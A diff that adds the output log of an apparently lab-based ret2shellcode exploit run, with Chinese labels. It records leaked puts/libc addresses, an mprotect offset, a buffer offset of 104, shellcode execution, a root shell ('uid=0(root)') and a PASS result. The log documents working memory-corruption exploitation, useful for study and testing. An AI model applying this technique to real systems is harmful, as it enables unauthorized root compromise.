@@ -1,0 +1,28 @@
+[*] puts@plt   = 0x80483e0
+[*] puts@got   = 0x804a014
+[*] main       = 0x804852d
+[*] buf2       = 0x804a080  (page 0x804a000)
+[*] puts 偏移   = 0x73290
+[*] mprotect   = 0x11c5a0
+[*] shellcode  44 字节
+
+[+] 尝试阶段2偏移 offset2=104
+[x] Starting local process '/root/lab2/targets/ex2a/ret2shellcode'
+[+] Starting local process '/root/lab2/targets/ex2a/ret2shellcode': pid 8208
+[*] 泄漏 puts() = 0xf7d55290
+[*] libc base  = 0xf7ce2000
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 9B
+[x] Receiving all data: 22B
+[x] Receiving all data: 61B
+[+] Receiving all data: Done (61B)
+[*] Process '/root/lab2/targets/ex2a/ret2shellcode' stopped with exit code 0 (pid 8208)
+bye bye ~R2S_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+
+
+==== 结论 ====
+shellcode 执行并拿到 shell : True
+阶段2 实际偏移 = 104
+RESULT: PASS
